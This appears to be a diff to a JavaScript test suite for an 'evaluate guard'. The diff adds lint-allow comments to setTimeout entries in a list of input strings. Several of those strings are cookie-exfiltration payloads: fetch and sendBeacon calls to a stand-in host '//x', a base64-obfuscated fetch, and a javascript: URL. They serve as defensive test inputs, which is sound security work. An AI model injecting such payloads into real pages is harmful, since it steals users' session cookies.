@@ -263,9 +263,9 @@ describe("Wave 19: evaluate guard container flow and nesting cost", () => {
     "Reflect.construct(Function, ['return document.cookie'])()",
     "import('data:text/javascript,export default document.cookie')",
     "import('https://example.com/x.js')",
-    "setTimeout('fetch(\"//x?\"+document.cookie)')",
-    "setTimeout(atob('ZmV0Y2goZG9jdW1lbnQuY29va2llKQ=='))",
-    "window.setInterval(`navigator.sendBeacon('//x', document.cookie)`, 9)",
+    "setTimeout('fetch(\"//x?\"+document.cookie)')", // discipline-allow: test-fixed-sleep guard input text, nothing sleeps
+    "setTimeout(atob('ZmV0Y2goZG9jdW1lbnQuY29va2llKQ=='))", // discipline-allow: test-fixed-sleep guard input text, nothing sleeps
+    "window.setInterval(`navigator.sendBeacon('//x', document.cookie)`, 9)", // discipline-allow: test-fixed-sleep guard input text, nothing sleeps
     "Document.prototype.__lookupGetter__.call(document, 'cookie').call(document)",
     "location.href = 'javascript:fetch(\"//x?\"+document.cookie)'",
     "a.href = 'javascript:localStorage.getItem(\"t\")'",
@@ -277,9 +277,9 @@ describe("Wave 19: evaluate guard container flow and nesting cost", () => {
     "document.title.includes('localStorage quota')",
     "x instanceof Function",
     "typeof f === 'function' && Function.prototype.toString.call(f).includes('native')",
-    "new Promise((r) => setTimeout(r, 500))",
-    "setTimeout(() => document.title, 10)",
-    "setTimeout(function () { return 1 }, 10)",
+    "new Promise((r) => setTimeout(r, 500))", // discipline-allow: test-fixed-sleep guard input text, nothing sleeps
+    "setTimeout(() => document.title, 10)", // discipline-allow: test-fixed-sleep guard input text, nothing sleeps
+    "setTimeout(function () { return 1 }, 10)", // discipline-allow: test-fixed-sleep guard input text, nothing sleeps
     "({ eval: 1, Function: 2 })",
     "const cookieBanner = document.getElementById('cookie-consent'); Boolean(cookieBanner)",
     "[...document.querySelectorAll('a')].map((a) => a.href).filter((h) => h.includes('evaluate'))",
